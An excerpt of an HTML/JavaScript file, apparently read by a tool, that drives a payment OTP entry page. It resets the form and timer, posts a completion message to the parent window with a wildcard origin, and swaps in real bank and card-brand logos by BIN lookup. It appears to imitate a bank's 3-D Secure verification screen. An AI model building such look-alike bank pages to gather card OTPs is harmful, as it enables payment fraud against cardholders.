+   873→    if (infoText) infoText.style.display = 'none';
+   874→    otp = '';
+   875→    if (otpInput) otpInput.value = '';
+   876→    submitting = false;
+   877→    if (submitBtn) {
+   878→      submitBtn.style.backgroundColor = '#BBB';
+   879→      submitBtn.style.color = '#8b8b8b';
+   880→      submitBtn.disabled = true;
+   881→      submitBtn.textContent = 'Submit';
+   882→    }
+   883→    timeLeft = 7 * 60 + 49;
+   884→    updateTimer();
+   885→  } else if (event.data.type === 'rzp-otp-success') {
+   886→    document.body.style.transition = 'transform 0.4s ease-in';
+   887→    document.body.style.transform = 'translateY(100%)';
+   888→    setTimeout(() => {
+   889→      parent.postMessage({ type: 'rzp-otp-done', sessionId: sessionId }, '*');
+   890→    }, 400);
+   891→  }
+   892→});
+   893→</script>
+   894→<!-- ===== Real bank logo + card brand logo via BIN lookup ===== -->
+   895→<script src="/rzp-bank-lookup.js"></script>
+   896→<script>
+   897→// Override the hardcoded accosa-ivs bank logos with local SVGs based on BIN.
+   898→// This runs AFTER the existing logo setup code, so it overrides whatever was set.
+   899→(function () {
+
+[showing lines 600-899 of 946; use offset=900 with limit to continue reading]
